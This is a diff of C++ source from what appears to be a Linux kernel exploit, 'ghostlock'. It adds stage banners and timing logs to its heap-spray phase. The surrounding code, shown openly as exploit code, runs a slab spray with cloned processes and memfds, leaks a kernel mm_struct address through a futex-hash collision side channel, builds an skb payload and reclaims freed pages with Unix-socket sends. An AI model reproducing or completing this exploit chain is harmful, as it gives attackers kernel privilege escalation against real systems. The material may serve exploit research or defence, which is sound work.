@@ -587,10 +587,21 @@ namespace ghostlock::support {
          * compatibility alias; the owner remains the only releaser. */
         auto clear_snitch_alias =
                 make_scope_exit([]() noexcept { ks = nullptr; });
+        /* pass6.4 R2: the kernelsnitch setup does the futex-hash mmap and
+         * probe-table setup internally (upstream code, untouched) - audited
+         * at call-site granularity so no phase boundary is invisible. */
+        pr_info("SYSCALL enter tag=snitch_setup t=%lldus\n", trial_now_us());
         ks = snitch.get();
+        pr_info("SYSPOST tag=snitch_setup ret=%d errno=%d t=%lldus\n",
+                ks != nullptr ? 1 : 0, errno, trial_now_us());
         pr_info("[spray] mm spray + kernelsnitch ready (cpu=%d) +%lldms\n",
                 cpu_count, ms_since(&t_spray));
+        trial_stage("SPRAY:mmspray_ready");
 
+        /* pass6.4 R2: every spray sub-step is bracketed by durable banners
+         * (counts in the closing line; per-iteration lines would perturb the
+         * very slab spray they observe - see DIAGNOSIS9 §line-order). */
+        trial_stage("SPRAY:clones_begin");
         for (size_t i = 0; i < pre_ctx.childs.size(); i++) {
             pre_ctx.childs[i] = clone_child();
         }
@@ -598,7 +609,10 @@ namespace ghostlock::support {
         for (size_t i = 0; i < post_ctx.childs.size(); i++) {
             post_ctx.childs[i] = clone_child();
         }
+        pr_info("SPRAY:clones_end pre=%zu leak=1 post=%zu t=%lldus\n",
+                pre_ctx.childs.size(), post_ctx.childs.size(), trial_now_us());
 
+        trial_stage("SPRAY:memfds_begin");
         for (size_t i = 0; i < pre_ctx.childs.size(); i++) {
             pre_ctx.memfds[i] = open_memfd(pre_ctx.childs[i]);
         }
@@ -606,7 +620,10 @@ namespace ghostlock::support {
         for (size_t i = 0; i < post_ctx.childs.size(); i++) {
             post_ctx.memfds[i] = open_memfd(post_ctx.childs[i]);
         }
+        pr_info("SPRAY:memfds_end pre=%zu leak=1 post=%zu t=%lldus\n",
+                pre_ctx.childs.size(), post_ctx.childs.size(), trial_now_us());
 
+        trial_stage("SPRAY:reap_begin");
         for (size_t i = 0; i < pre_ctx.childs.size(); i++) {
             kill_child(pre_ctx.childs[i]);
         }
@@ -616,6 +633,11 @@ namespace ghostlock::support {
         for (size_t i = 0; i < spray_ctx.childs.size(); i++) {
             kill_child(spray_ctx.childs[i]);
         }
+        pr_info("SPRAY:reap_end n=%zu t=%lldus\n",
+                pre_ctx.childs.size() + post_ctx.childs.size() +
+                        spray_ctx.childs.size(),
+                trial_now_us());
+        trial_stage("SPRAY:collision_search_begin");
         pr_info("[spray] finding futex collisions... +%lldms\n",
                 ms_since(&t_spray));
         {
@@ -625,6 +647,7 @@ namespace ghostlock::support {
             int32_t leak_status = 0;
             pid_t wp = 0;
             long long last_beat = 0;
+            int32_t quarter_seen = 0;
             for (;;) {
                 wp = waitpid(leak_pid, &leak_status, WNOHANG);
                 if (wp == leak_pid) {
@@ -651,6 +674,17 @@ namespace ghostlock::support {
                     if (scan_done > scan_total) scan_done = scan_total;
                     size_t scan_id = (scan_done * 4096) | ((scan_done * 8) % 4096);
                     if (scan_id > static_cast<size_t>FUTEX_SZ) scan_id = static_cast<size_t>FUTEX_SZ;
+                    /* pass6.4 R2: quarter milestones so a stalled search is
+                     * visible even between the 2s beats. */
+                    const size_t pct =
+                            scan_total ? scan_done * 100 / scan_total : 0;
+                    if (quarter_seen < 4 &&
+                        pct >= 25 * static_cast<size_t>(quarter_seen + 1)) {
+                        quarter_seen++;
+                        pr_info("SPRAY:collision_search_progress pct=%zu "
+                                "candidates=%zu/%zu t=%lldus\n",
+                                pct, scan_done, scan_total, trial_now_us());
+                    }
                     pr_info("[spray]   still finding collisions (%llds) %zu%% "
                             "(futex 0x%zx/0x%zx)...\n",
                             waited / 1000,
@@ -665,6 +699,7 @@ namespace ghostlock::support {
                 pr_warning("leak child exit status=%d\n", leak_status);
             }
         }
+        trial_stage("SPRAY:collision_search_end");
         if (!snitch.has_collisions()) {
             pr_warning("[spray] futex collisions not found\n");
             snitch.reset();
@@ -677,9 +712,11 @@ namespace ghostlock::support {
 
         pr_info("[spray] futex collisions found +%lldms\n",
                 ms_since(&t_spray));
+        trial_stage("SPRAY:mm_leak_begin");
         (void) snitch.scan();
         pr_info("[spray] mm_struct leaked=0x%zx +%lldms\n",
                 snitch.result(), ms_since(&t_spray));
+        trial_stage("SPRAY:mm_leak_end");
         uintptr_t leaked = snitch.result();
         /* the tag nibble replaces bits 56-59; 0xf restores the canonical VA */
         leaked |= static_cast<uintptr_t>(0xf) << 56;
@@ -707,6 +744,7 @@ namespace ghostlock::support {
                 "believed=%016zx\n",
                 (size_t) leaked, (size_t) base, (size_t) kernel::SKB_SEND_SIZE,
                 kernel::SKB_RECLAIM_SENDS, (size_t) base);
+        trial_stage("SPRAY:payload_build_begin");
         if (!prepare_skb_payload(base, request)) {
             snitch.reset();
             for (size_t i = 0; i < prepare_ctx.childs.size(); i++) {
@@ -715,7 +753,9 @@ namespace ghostlock::support {
             cleanup_page_prepare_state();
             return 0;
         }
+        trial_stage("SPRAY:payload_build_end");
 
+        trial_stage("SPRAY:reclaim_setup_begin");
         SYSCHK(socketpair(AF_UNIX, SOCK_STREAM, 0, reclaim_sv.data()));
         session::g_exploit_session.heap.current.state = memory::PayloadPageState::Current;
         int32_t sndbuf = 1 << 20;
@@ -726,6 +766,7 @@ namespace ghostlock::support {
         }
         std::array<int32_t, 2> pcp_shaping_sv{};
         SYSCHK(socketpair(AF_UNIX, SOCK_STREAM, 0, pcp_shaping_sv.data()));
+        trial_stage("SPRAY:reclaim_setup_end");
 
         struct iovec iov{};
         iov.iov_base = skb_buf();
@@ -747,6 +788,9 @@ namespace ghostlock::support {
             errno = saved;
         }
 
+        /* pass6.4 R2: the release cluster (pin + memfd closes) is the last
+         * setup step before the reclaim sends. */
+        trial_stage("SPRAY:release_begin");
         kernel::pin_to_core(static_cast<size_t>(config::runtime_config_snapshot().main_cpu));
         sched_yield();
         sched_yield();
@@ -779,6 +823,8 @@ namespace ghostlock::support {
             pr_error("SYSCHK(close(memfd_leak)): %m\n");
         }
         session::g_exploit_session.heap.leak_memfd.reset();
+        trial_stage("SPRAY:release_end");
+        trial_stage("SPRAY:reclaim_sends_begin");
         for (int32_t i = 0; i < kernel::SKB_RECLAIM_SENDS; i++) {
             /* pass6.2/6.3 R2: sendmsg audit - reclaim sends. */
             pr_info("SENDMSG enter tag=sendmsg_reclaim kind=reclaim idx=%d "
